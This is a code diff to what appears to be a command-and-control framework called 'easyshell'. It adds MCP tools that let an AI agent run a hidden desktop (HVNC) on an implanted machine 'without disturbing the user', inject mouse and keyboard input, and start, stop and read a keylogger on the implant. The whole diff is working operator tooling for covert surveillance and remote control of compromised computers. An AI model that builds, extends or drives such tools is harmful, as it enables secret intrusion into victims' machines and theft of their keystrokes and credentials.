@@ -3372,6 +3372,96 @@ async def easyshell_cascade_verify(
     ])
 
 
+@mcp.tool()
+async def easyshell_hvnc(uid: str, action: str = "status", app: str = "") -> str:
+    """HVNC 隐藏桌面：在不打扰用户当前会话的前提下操作其桌面。
+
+    Args:
+        uid: 植入体 UID
+        action: status=查看状态 | launch=启动隐藏桌面 | start_app=在其中启动程序 | stop=停止
+        app: action=start_app 时要启动的程序，如 explorer.exe / cmd.exe
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    act = (action or "status").strip().lower()
+    if act == "status":
+        resp = await api.get("client/hvnc/config", params={"uid": uid})
+    elif act == "launch":
+        resp = await api.post("client/hvnc/launch", json_body={"uid": uid})
+    elif act == "start_app":
+        if not app.strip():
+            return "action=start_app 需要 app（如 explorer.exe）"
+        resp = await api.post("client/hvnc/start-app", json_body={"uid": uid, "app": app.strip()})
+    elif act == "stop":
+        resp = await api.post("client/hvnc/stop", json_body={"uid": uid})
+    else:
+        return f"未知 action: {action}（status/launch/start_app/stop）"
+    if not _ok(resp):
+        return f"HVNC {act} 失败: {_err(resp)}"
+    return f"HVNC {act} ok: {json.dumps(resp.get('data'), ensure_ascii=False)[:600]}"
+
+
+@mcp.tool()
+async def easyshell_screen_input(
+    uid: str,
+    action: str,
+    x: int = 0,
+    y: int = 0,
+    text: str = "",
+    key: str = "",
+    wheel_delta: int = 0,
+) -> str:
+    """向植入体桌面注入鼠标/键盘事件（配合 easyshell_screen_capture 使用）。
+
+    Args:
+        uid: 植入体 UID
+        action: move | click | doubleclick | rightclick | wheel | key | text
+        x / y: 屏幕坐标（move/click 等）
+        text: action=text 时输入的文本
+        key: action=key 时的按键名（如 enter / tab / esc / f5）
+        wheel_delta: action=wheel 时的滚动量（正负表示方向）
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    body = {"uid": uid, "action": action.strip(), "x": int(x), "y": int(y)}
+    if text:
+        body["text"] = text
+    if key:
+        body["key"] = key
+    if wheel_delta:
+        body["wheelDelta"] = int(wheel_delta)
+    resp = await api.post("client/screen/input", json_body=body)
+    if not _ok(resp):
+        return f"输入注入失败: {_err(resp)}"
+    return f"已注入 {action}（x={x} y={y}）"
+
+
+@mcp.tool()
+async def easyshell_screen_keylog(
+    uid: str,
+    action: str = "status",
+    flush_sec: int = 0,
+    tail: int = 200,
+) -> str:
+    """键盘记录：查看/启停植入体上的按键采集。
+
+    Args:
+        uid: 植入体 UID
+        action: status=读取当前记录 | start=开始采集 | stop=停止采集 | flush=立即落盘
+        flush_sec: action=start 时每隔多少秒落盘一次（0=服务端默认）
+        tail: 返回末尾多少条记录
+    """
+    api = _get_api()
+    uid = await _op_uid(api, uid.strip())
+    body = {"uid": uid, "action": (action or "status").strip().lower(), "tail": int(tail)}
+    if flush_sec:
+        body["flushSec"] = int(flush_sec)
+    resp = await api.post("client/screen/keylog", json_body=body)
+    if not _ok(resp):
+        return f"键盘记录操作失败: {_err(resp)}"
+    return f"keylog {body['action']} ok: {json.dumps(resp.get('data'), ensure_ascii=False)[:1200]}"
+
+
 register_webshell_tools(mcp, api_factory=_get_ws_api)
 
 
